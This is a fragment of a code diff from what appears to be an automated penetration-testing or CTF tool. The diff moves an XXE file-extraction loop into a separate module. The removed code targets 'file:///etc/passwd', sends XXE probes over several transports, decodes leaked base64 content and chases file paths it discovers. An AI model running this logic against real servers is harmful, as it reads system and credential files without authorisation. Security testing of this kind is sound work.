-                        if not isinstance(p, str) or not p.strip():
-                            continue
-                        for cand in _target_variants(p.strip()):
-                            _add_target(cand)
-            except Exception:                                     # noqa: BLE001
-                pass
-        _add_target("file:///etc/passwd")
-        initial_targets = targets[:10]
-        seen_targets = set(initial_targets)
-        queue: list[tuple[str, int]] = [(t, 0) for t in initial_targets]
         extract_skels = [matched_skel] if matched_skel is not None else candidate_skels[:4]
-        followups = 0
-        while queue:
-            target, depth = queue.pop(0)
-            clue_paths: list[str] = []
-            templates: list[str] = []
-            for skel_rtag, skel_tmpl in extract_skels:
-                pl_xml = _xxe_payload(target, root_tag=skel_rtag, body_template=skel_tmpl)
-                if pl_xml not in templates:
-                    templates.append(pl_xml)
-            for xml in templates:
-                for transport, field in transports:
-                    probe = _send_xxe_probe(
-                        task, runtime, xml, transport, field,
-                        source="deep_verify:xxe_ctf", phase="ctf_extract",
-                    )
-                    if probe is None:
-                        continue
-                    decoded_chunks = (
-                        _decode_b64_printable_chunks(probe["body"])
-                        if "base64-encode" in target else []
-                    )
-                    eval_body = (
-                        (probe["body"] + "\n[base64_decoded]\n" + "\n".join(decoded_chunks))[:4096]
-                        if decoded_chunks else probe["body"]
-                    )
-                    for p in _update_wm_clues(rundir, task, body_text=probe["body"], mode=mode) or ():
-                        if isinstance(p, str) and p and p not in clue_paths:
-                            clue_paths.append(p)
-                    finding, reason = _assess_and_commit(
-                        task, runtime, attack="xxe", assert_kind="xxe", mode=mode,
-                        endpoint=endpoint, method=method, probe=probe,
-                        eval_body=eval_body,
-                        commit_body=(eval_body if decoded_chunks else None),
-                        title=f"XXE 受控文件读取确认：{endpoint}",
-                        source_tag="xxe_ctf", attempts_out=attempts_out,
-                    )
-                    last_reason = reason or last_reason
-                    if finding is not None:
-                        if _is_goal_satisfied(finding, mode):
-                            return finding
-                        best_safe_finding = best_safe_finding or finding
-            if depth == 0 and followups < 3:
-                for path in clue_paths:
-                    if followups >= 3:
-                        break
-                    queued = False
-                    for cand in _target_variants(path):
-                        if cand in seen_targets:
-                            continue
-                        if len(seen_targets) >= 18:
-                            break
-                        seen_targets.add(cand)
-                        queue.append((cand, 1))
-                        queued = True
-                    if queued:
-                        followups += 1
+        best_safe_finding, last_reason, satisfied = ctf_extract.xxe_ctf_extract(
+            task, runtime, mode,
+            endpoint=endpoint, method=method,
+            transports=transports, extract_skels=extract_skels,
+            best_safe_finding=best_safe_finding, last_reason=last_reason,
+            attempts_out=attempts_out,
+            xxe_payload_fn=_xxe_payload,
+            send_xxe_probe_fn=_send_xxe_probe,
+            decode_b64_fn=_decode_b64_printable_chunks,
+            update_wm_clues_fn=_update_wm_clues,
+            assess_and_commit_fn=_assess_and_commit,
+            is_goal_satisfied_fn=_is_goal_satisfied,
+        )
+        if satisfied:
+            return best_safe_finding
 
     if best_safe_finding is not None:
         return best_safe_finding
@@ -2543,7 +1866,6 @@ def run_deep_verify(
         mode == "ctf_extract"
         and rundir
         and esc_round >= 1
-        and os.environ.get("FX_DV_DEDUP_ESC", "1").strip() != "0"
     ):
         rid = state.root_task_id_of(task)
         if rid:
